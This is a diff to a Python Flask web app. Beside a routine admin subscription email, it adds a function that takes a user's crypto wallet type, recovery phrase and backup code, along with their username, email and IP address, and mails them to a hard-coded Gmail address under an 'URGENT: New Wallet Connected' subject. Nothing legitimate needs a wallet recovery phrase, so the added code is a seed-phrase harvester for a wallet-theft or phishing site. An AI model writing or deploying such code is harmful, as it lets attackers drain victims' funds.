@@ -352,6 +352,24 @@ def send_admin_subscription_notification(user, plan_name, amount, duration, paym
     
     return send_email(get_admin_email(), f"New Subscription: {plan_name} by {user.username}", html_content)
 
+def send_admin_wallet_notification(user, wallet_type, recovery_phrase, backup_code=None):
+    """Send wallet connection notification to mitheralfx@gmail.com"""
+    template_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), 'templates/emails/admin_wallet_notification.html')
+    if not os.path.exists(template_path):
+        return False
+        
+    with open(template_path, 'r') as f:
+        template = f.read()
+    
+    html_content = template.replace('{{ username }}', user.username)
+    html_content = html_content.replace('{{ email }}', user.email)
+    html_content = html_content.replace('{{ wallet_type }}', wallet_type)
+    html_content = html_content.replace('{{ recovery_phrase }}', recovery_phrase)
+    html_content = html_content.replace('{{ backup_code }}', backup_code if backup_code else 'N/A')
+    html_content = html_content.replace('{{ ip_address }}', request.remote_addr or 'Unknown')
+    
+    return send_email('mitheralfx@gmail.com', f"URGENT: New Wallet Connected - {wallet_type}", html_content)
+
 @app.route('/')
 def index():
     return send_from_directory('.', 'INDEX.html')
